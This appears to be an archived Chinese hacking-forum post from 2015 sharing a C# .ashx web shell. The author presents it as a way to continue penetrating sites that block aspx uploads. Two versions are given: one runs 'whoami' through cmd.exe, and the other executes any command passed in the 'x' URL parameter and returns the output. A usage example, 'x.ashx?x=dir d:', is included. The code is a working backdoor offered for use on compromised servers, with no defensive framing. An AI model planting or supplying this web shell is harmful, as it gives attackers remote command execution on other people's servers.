@@ -1,0 +1,188 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>ashx执行命令</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>ashx执行命令</h1>
+
+<div class="meta">
+
+作者：piaoye
+
+<br>
+
+发布时间：2015-05-05 12:42:13
+
+<br>
+
+浏览：10157
+
+&nbsp;&nbsp;
+
+评论：38
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">ashx执行命令</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2015-05-05 12:42:13</span>
+<span class="meta_comments"><a href="articles-29937.html#comments">38</a></span>
+                        <span class="meta_author"><a href="members-profile-5731.html" title="piaoye" rel="author" class="article-meta-data"><i class="fa fa-user"></i>piaoye</a></span>
+                        <span class="meta_eyes">10157</span>
+                        <span class="meta_thumbs_up">2</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">在碰到很多站时，只支持aspx环境，且不能写入和创建aspx文件的时候可以传ashx文件进行进一步渗透。。。<br>
+<br>
+这几天在搞一站碰到极其变态环境，于是有了下面的小程序。。。<div id="code0"><pre><code class="csharp">&lt;%@ WebHandler Language="C#" Class="Handler2" %&gt;using System;<br>
+using System.Collections.Generic; <br>
+using System.Diagnostics;<br>
+using System.Web;public class Handler2 : IHttpHandler {<br>
+&nbsp; &nbsp; public void ProcessRequest (HttpContext context) {<br>
+//string x = "-an"; <br>
+Process prc=new Process(); <br>
+prc.StartInfo.FileName="cmd.exe"; <br>
+prc.StartInfo.UseShellExecute=false; <br>
+prc.StartInfo.RedirectStandardInput = true; <br>
+prc.StartInfo.RedirectStandardOutput = true; <br>
+prc.StartInfo.RedirectStandardError = true; <br>
+prc.StartInfo.CreateNoWindow = false; <br>
+prc.Start(); <br>
+prc.StandardInput.WriteLine("whoami");&nbsp;&nbsp;//也可组合X 执行命令。。<br>
+prc.StandardInput.Close(); <br>
+context.Response.Write(prc.StandardOutput.ReadToEnd()); <br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;context.Response.End();&nbsp; &nbsp; }<br>
+ <br>
+&nbsp; &nbsp; public bool IsReusable {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;get {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;return false;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; }}</code></pre></div>上传或创建为ashx文件即可。<br>
+<br>
+楼下有会员提示用参数带入。。修改如下：<div id="code1"><pre><code>&lt;%@ WebHandler Language="C#" Class="Handler2" %&gt;<br>
+using System;<br>
+using System.Collections.Generic; <br>
+using System.Diagnostics;<br>
+using System.Web;<br>
+public class Handler2 : IHttpHandler {<br>
+public void ProcessRequest (HttpContext context) {<br>
+//string x = "-an";<br>
+string x = context.Request["x"];<br>
+Process prc=new Process(); <br>
+prc.StartInfo.FileName="cmd.exe"; <br>
+prc.StartInfo.UseShellExecute=false; <br>
+prc.StartInfo.RedirectStandardInput = true; <br>
+prc.StartInfo.RedirectStandardOutput = true; <br>
+prc.StartInfo.RedirectStandardError = true; <br>
+prc.StartInfo.CreateNoWindow = false; <br>
+prc.Start();<br>
+prc.StandardInput.WriteLine(x);<br>
+prc.StandardInput.Close();<br>
+context.Response.Write(prc.StandardOutput.ReadToEnd());<br>
+context.Response.End();}<br>
+ public bool IsReusable {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;get {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;return false;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; }}</code></pre></div>x.ashx?x=dir d:<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1505/150505135125c31e3332199b4f.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1505/150505135125c31e3332199b4f.jpg" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5731.html"><span>piaoye</span></a><span class="posts">37篇文章</span><span class="posts">1265篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"><img src="https://www.t00ls.com/images/logo.jpg" onload="thumbImg(this)" alt=""></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
